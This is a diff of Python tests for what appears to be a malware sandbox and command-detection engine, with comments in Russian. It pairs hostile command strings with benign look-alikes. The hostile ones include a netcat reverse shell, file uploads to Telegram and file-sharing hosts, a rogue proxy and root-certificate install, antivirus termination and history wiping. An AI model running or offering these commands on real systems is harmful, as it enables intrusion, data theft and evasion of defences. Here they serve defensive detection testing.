@@ -43,7 +43,7 @@ def level(*events, disk=None, trusted=False, name="app.exe", repeats=None):
     return c.verdict()[0], set(c.acts)
 
 
-def review_tests():
+def gemini_tests():
     """Замечания Gemini от 26.12: каждое — отдельной проверкой."""
     def cmd(c, f=J.judge_command):
         k = J.Case()
@@ -60,7 +60,7 @@ def review_tests():
         check("правила: " + name, code in cmd(c), cmd(c))
     check("правила: обычная запись программы — не улика", not cmd("reg add HKCU\\Software\\App /v Path /d \"C:\\Program Files\\App\\a.exe\" /f"))
     check("тысячи комментариев не прячут команду", "LOG_WIPE" in cmd("# просто слова\n" * 9000 + "Clear-EventLog Security\n", J.judge_text))
-    check("[char] с нулём впереди", J.text_layers(b"[char]065+[char]0x42")[0] == "AB")
+    check("[char] с нулём впереди", J.text_layers(b"[char]065+[char]0x42")[0].strip("'") == "AB")
     mine, his = "bc1q" + "q" * 38, "bc1q" + "a" * 38
     check("подмена кошелька видна, даже если вор потом перечитал буфер", "CLIP_SWAP" in level(("clip_get", mine), ("clip_set", his), ("clip_get", his))[1])
     check("вернула тот же адрес — не подмена", "CLIP_SWAP" not in level(("clip_get", mine), ("clip_set", mine))[1])
@@ -457,6 +457,99 @@ def review_tests():
     check("зацикленный документ не съедает память", time.time() - t0 < 3)
 
 
+def fresh_tests():
+    """Приёмы, добавленные 26.12: у каждого есть опасный пример и похожий обычный."""
+    def cmd(c, f=J.judge_command):
+        k = J.Case()
+        f(k, c)
+        return set(k.acts)
+    for code, bad, good in (
+            ("ROOT_CERT", "certutil -addstore -f Root C:\\Temp\\ca.cer", "certutil -hashfile a.iso SHA256"),
+            ("PROXY", "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /v AutoConfigURL /d http://a.example/p.pac /f",
+             "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /v ProxyServer /d 127.0.0.1:8888 /f"),
+            ("BROWSER_SPY", "chrome.exe --remote-debugging-port=9222 --user-data-dir=\"C:\\Users\\a\\AppData\\Local\\Google\\Chrome\\User Data\"", "chrome.exe --remote-debugging-port=9222 --user-data-dir=C:\\dev\\profile"),
+            ("SAFE_MODE", "bcdedit /set {current} safeboot minimal", "bcdedit /enum"),
+            ("TUNNEL", "ngrok tcp 3389", "ngrok version"),
+            ("UPLOAD", "curl -F document=@C:\\a.zip https://api.telegram.org/bot1/sendDocument", "curl -F file=@a.zip https://intranet.example/upload"),
+            ("TRACES", "del %APPDATA%\\Microsoft\\Windows\\PowerShell\\PSReadLine\\ConsoleHost_history.txt", "del C:\\build\\history.txt"),
+            ("WIFI", "netsh wlan show profile name=home key=clear", "netsh wlan show profiles"),
+            ("LOL_RUN", "regasm.exe /U C:\\Users\\a\\AppData\\Local\\Temp\\x.dll", "regasm.exe C:\\Program Files\\App\\x.dll"),
+            ("HIDE_USER", "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\SpecialAccounts\\UserList\" /v help /t REG_DWORD /d 0 /f", "net user"),
+            ("LOCKS", "reg add HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\System /v EnableSmartScreen /t REG_DWORD /d 0 /f", "reg add HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\System /v EnableSmartScreen /t REG_DWORD /d 1 /f")):
+        check("приём " + code, code in cmd(bad), cmd(bad))
+        check("обычная команда вместо " + code, code not in cmd(good), cmd(good))
+    # порядок слов, большие и маленькие буквы, похожие имена
+    for code, cs in {"TUNNEL": ("ssh -R 8080:127.0.0.1:80 u@h.example", "msiexec /qn /i ScreenConnect.msi", "msiexec /i ScreenConnect.msi /qn"),
+                     "REMOTE": ("nc -e cmd.exe 192.0.2.1 4444", "ncat.exe 192.0.2.1 4444 -e powershell"),
+                     "AV_KILL": ("taskkill /f /im MsMpEng.exe", "Stop-Process -Name avp"),
+                     "UPLOAD": ("curl https://gofile.io/uploadFile -F file=@a.zip", "curl -Ffile=@a.zip https://file.io", "curl -T a.zip http://192.0.2.7/x"),
+                     "LOL_RUN": ("mshta https://a.example/x.hta", "rundll32.exe C:\\a\\p.png Main", "control.exe C:\\Users\\Public\\a.cpl"),
+                     "ROOT_CERT": ("certutil /addstore root a.cer",)}.items():
+        for c in cs:
+            check("другая запись: " + c, code in cmd(c), cmd(c))
+    for c in ("curl -s -f http://127.0.0.1:8080/health", "curl -f -o u.zip http://192.168.1.5/u.zip", "C:\\Apps\\FanControl.exe -c %APPDATA%\\fan.json", "Get-AccessControl %TEMP%\\a",
+              "Get-Process -Name MsMpEng", "nc -l 80", "ssh -r a", "ssh user@host ls", "taskkill /f /im notepad.exe", "msiexec /i ScreenConnect.msi", "rundll32 shell32.dll,Control_RunDLL a.cpl",
+              "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\SpecialAccounts\\UserList\" /v a /t REG_DWORD /d 0x1 /f", "expand a.cab -F:* C:\\t"):
+        got = cmd(c) - {"UNSIGNED", "KILL", "L_DOWNLOAD"}
+        check("обычная команда без тревоги: " + c, not got, got)
+
+    def reg(k, v, d):
+        return J.rules.registry_code(k, v, d)
+    ie = "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings"
+    sm = "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager"
+    for k, v, d, want in ((ie, "ProxyServer", "127.0.0.1:8888", False), (ie, "ProxyServer", "http=127.0.0.1:80;https=evil.example:443", True), (ie, "ProxyServer", "127.evil.example:80", True),
+                          (ie, "ProxyServer", " 192.0.2.4:8080", True), (ie, "ProxyServer", "localhost:3128", False), (ie, "AutoConfigURL", "http://127.0.0.1:9090/pac", False),
+                          (ie, "AutoConfigURL", "http://a.example/p.pac", True), (sm, "PendingFileRenameOperations", "\\??\\C:\\Temp\\presets.tmp", False),
+                          (sm, "PendingFileRenameOperations", "\\??\\C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\MsMpEng.exe", True)):
+        check(f"реестр: {v}={d}", bool(reg(k, v, d)) == want, reg(k, v, d))
+    import time as _t
+    t0 = _t.time()
+    J.rules.whole("\n" * 200000 + "a\n#")
+    check("пустые строки не вешают разбор", _t.time() - t0 < 2, round(_t.time() - t0, 1))
+    check("просто запрос страницы — не отправка", "DOC_SEND" not in level(("read", "c:\\d\\a.docx"), ("read", "c:\\d\\b.jpg"), ("read", "c:\\d\\c.pdf"), ("http", "GET", "http://a.example/"))[1])
+    check("снимок экрана после отправки", "SCREEN" not in level(("net_send", 500), ("screenshot",))[1])
+    W = J.rules.whole
+    check("слово cmd в имени", not W("$myCmd=1\n$c = New-Object Net.Sockets.TCPClient('a',1)\n$s=$c.GetStream()"))
+    check("клавиша Esc и журнал", not W("[U]::GetAsyncKeyState(27)\n'x' | Out-File log.txt"))
+    check("обратное соединение", W("$c = New-Object Net.Sockets.TCPClient('a',1)\n$s=$c.GetStream()\niex $d") == [("REMOTE", "обратное соединение")])
+    check("просто проверка порта", not W("$c = New-Object Net.Sockets.TcpClient\n$c.Connect('a',80)"))
+    check("примечания не считаются", not W("# iex\n$c = New-Object Net.Sockets.TCPClient('a',1)\n$s=$c.GetStream()"))
+    docs = [("read", "c:\\d\\" + x) for x in ("a.docx", "b.jpg", "c.pdf")]
+    send = ("net_send", 500)
+    check("документы ушли в интернет", "DOC_SEND" in level(*docs, send)[1])
+    check("сначала отправка, потом чтение", "DOC_SEND" not in level(send, *docs)[1])
+    check("подписанная программа отправляет документы", "DOC_SEND" not in level(*docs, send, trusted=True)[1])
+    check("пароли и отправка — опасно", level(("read", "c:\\u\\login data"), send)[0] == "threat")
+    check("прочёл пароли, но не отправил", level(("read", "c:\\u\\login data"))[0] == "suspicious")
+    check("пароли ушли в интернет", level(("read", "c:\\u\\login data"), ("leak", "c:\\u\\login data"))[0] == "threat")
+    import polygon_worker as PW
+    root = tempfile.mkdtemp()
+    os.makedirs(os.path.join(root, "filesys", "c", "u"))
+    secret = os.urandom(3000)
+    with open(os.path.join(root, "filesys", "c", "u", "wallet.dat"), "wb") as f:
+        f.write(secret)
+    for how, data, want in (("прямо", b"x" * 7 + secret, True), ("в Base64", b"data=" + base64.b64encode(b"ab" + secret) + b"&", True), ("другое", os.urandom(3000), False)):
+        w = PW.Watch.__new__(PW.Watch)
+        seen = []
+        w.job, w.marks, w.tail, w.key, w.note = {"root": root}, {}, b"", -1, lambda *a: seen.append(a)
+        w.mark("C:\\u\\wallet.dat")
+        for i in range(0, len(data), 700):                 # по частям
+            w.leaving(data[i:i + 700])
+        check("наблюдатель узнаёт украденное: " + how, any(x[0] == "leak" for x in seen) == want, seen[:2])
+    shutil.rmtree(root)
+    check("документ ушёл в интернет", level(("leak", "c:\\d\\a.docx"))[0] == "suspicious")
+    check("снимок экрана и отправка", "SCREEN" in level(("screenshot",), send)[1])
+    check("снимок экрана без отправки", level(("screenshot",))[0] == "clean")
+    check("тайные права через COM", "UAC_SKIP" in level(("moniker", "Elevation:Administrator!new:{3E5FC7F9-9A51-4367-9063-A120244FBEC7}"))[1])
+    k = J.Case()
+    k.add("YARA_AUTO", "MALPEDIA_Win_X_Auto")
+    k.add("UNSIGNED")
+    check("одно автоматическое правило не делает файл подозрительным", k.verdict()[0] == "clean", k.verdict())
+    c = pc.catalog()
+    check("каталог компонентов Windows находится", c is None or (c.lower().endswith(".clb") and os.path.getsize(c) > 0), c)
+    check("список адресов Windows", "HOSTS" in level(("write_open", "C:\\Windows\\System32\\drivers\\etc\\hosts", 2))[1])
+
+
 def kit_tests():
     """Набор для кражи и код на Python внутри программы. Адреса и имена собраны из кусков: готовых строк в проекте нет."""
     import base64
@@ -528,6 +621,79 @@ def rule_tests():
         check(f"правила молчат: {name}", not codes(text), str(codes(text)))
 
 
+LIVE = {
+    ".js": """function t(n, f) { try { WScript.Echo(n + "=" + f()); } catch (e) { WScript.Echo(n + "!" + e.number); } }
+t("hello", function () { return 1; });
+t("web", function () { var x = new ActiveXObject("MSXML2.XMLHTTP"); x.open("GET", "http://example.com/a.txt", false); x.send(); return x.status; });
+t("winhttp", function () { var x = new ActiveXObject("WinHttp.WinHttpRequest.5.1"); x.open("GET", "http://example.com/c.txt", false); x.send(); return x.status; });
+t("stream", function () { var x = new ActiveXObject("ADODB.Stream"); x.Type = 2; x.Open(); x.WriteText("x"); return x.Size; });
+""", ".vbs": """WScript.Echo "hello=" & CreateObject("Scripting.FileSystemObject").FolderExists("C:\\Windows")
+""", ".bat": "@echo hello=%USERNAME%\r\n"}
+
+
+def live():
+    """Обычные безвредные скрипты и правда выполняются внутри. Молчаливая поломка здесь выглядела бы как «плохого не увидел»."""
+    os.environ["POLYGON_DEBUG"] = "1"                      # иначе вывод скрипта не сохраняется
+    d = tempfile.mkdtemp()
+    for ext, text in LIVE.items():
+        f = os.path.join(d, "t" + ext)
+        with open(f, "w", encoding="ascii", newline="") as h:
+            h.write(text)
+        r = P.run(f, "t" + ext, "script", 60)[0]
+        said = str(r.get("say", ""))
+        want = {".js": ("hello=1", "web=200", "winhttp=200", "stream="), ".vbs": ("hello=True",), ".bat": ("hello=" + pc.USER,)}[ext]
+        check("скрипт выполняется внутри: " + ext, all(w in said for w in want), said[:300] or r.get("stop"))
+        got = {e[1] for e in r["events"]}
+        check("обычный скрипт не вызывает тревоги: " + ext, not got & {"dpapi", "remote_write", "leak", "critical"}, got)
+    shutil.rmtree(d)
+
+
+def machine_tests():
+    """Поддельный ПК не противоречит сам себе, а сеть и кража замечаются как надо."""
+    import datetime
+    import time
+    import struct
+    import polygon_worker as W
+    f = pc.face()
+    ids = [x[1] for x in f["procs"]]
+    check("номера процессов не повторяются, родитель старше ребёнка", len(ids) == len(set(ids)) and all(x[2] < x[1] or x[1] <= 4 for x in f["procs"]), f["procs"][:5])
+    check("запись о ключе Windows правильной длины", len(pc._product4()) == 1272)
+    at = lambda *a: datetime.datetime(*a, tzinfo=datetime.timezone.utc).timestamp()      # noqa: E731
+    check("перевод часов в США в нужную минуту", [pc.face_zone(at(*x))[1] for x in ((2026, 3, 8, 6, 59), (2026, 3, 8, 7, 1), (2026, 11, 1, 5, 59), (2026, 11, 1, 6, 1))] == [1, 2, 2, 1])
+    acpi = W.firmware("ACPI", int.from_bytes(b"FACP", "little"), pc.HW)
+    check("сумма байтов таблицы платы равна нулю", acpi and sum(acpi) & 0xFF == 0)
+    raw, at_, seen = W.firmware("RSMB", 0, pc.HW)[8:], 0, {}
+    while at_ < len(raw):
+        typ, n, h = struct.unpack_from("<BBH", raw, at_)
+        end = raw.index(b"\0\0", at_ + n) + 2
+        seen.setdefault(typ, []).append((h, raw[at_:at_ + n], raw[at_ + n:end].count(b"\0") - 1))
+        at_ = end
+    cpu, mem = seen[4][0][1], seen[17][0][1]
+    check("паспорт платы: кэш процессора и память ссылаются на свои записи", list(struct.unpack_from("<HHH", cpu, 0x1A)) == [x[0] for x in seen[7]] and struct.unpack_from("<H", mem, 4)[0] == seen[16][0][0], seen.keys())
+    check("паспорт платы: последняя запись короткая", len(seen[127][0][1]) == 4)
+
+    class Quiet(W.Watch):
+        def __init__(self):
+            self.key, self.tail, self.got, self.lost = -1, b"", [], []
+            self.marks = {"c:\\a.txt": [b"correct horse battery st"]}
+
+        def note(self, *a):
+            self.got.append(a)
+    import base64
+    word = b"xx correct horse battery staple yy"
+    for name, parts in (("как есть", [word]), ("по кусочкам", [word[:12], word[12:]]), ("в Base64", [b"d=" + base64.b64encode(word * 2)]), ("в Base64 для адресов", [base64.urlsafe_b64encode(b"\xff\xfe\xfb" + word * 2)]), ("цифрами", [word.hex().encode()])):
+        q = Quiet()
+        for x in parts:
+            q.leaving(x)
+        check("кража видна: " + name, ("leak", "c:\\a.txt") in q.got, q.got)
+    q, t0 = Quiet(), time.time()
+    for _ in range(1024):
+        q.leaving(os.urandom(768).hex().encode()[:1024])
+    check("отправка мегабайта по частям не тормозит", time.time() - t0 < 5, time.time() - t0)
+    check("случайное имя отличаем от настоящего сайта", [W.odd_name(x) for x in ("smartscreen.microsoft.com", "d1a2b3c4e5f6g7.cloudfront.net", "example.com", "xkqzvbnmtrw.com")] == [False, False, False, True])
+    check("сайты .invalid не существуют, адрес с паролем разбирается", not q.exists("nope.invalid") and q.exists("https://me:pw@example.com/x") and q.exists("https://[::1]/"))
+
+
 def sims(folder):
     for name, want in SIMS.items():
         L = []
@@ -538,9 +704,14 @@ def sims(folder):
 if __name__ == "__main__":
     review_tests()
     judge_tests()
+    gemini_tests()
+    machine_tests()
     script_tests()
     inside_tests()
     rule_tests()
+    fresh_tests()
+    if "--live" in sys.argv:
+        live()
     kit_tests()
     review_tests()
     speed_tests()
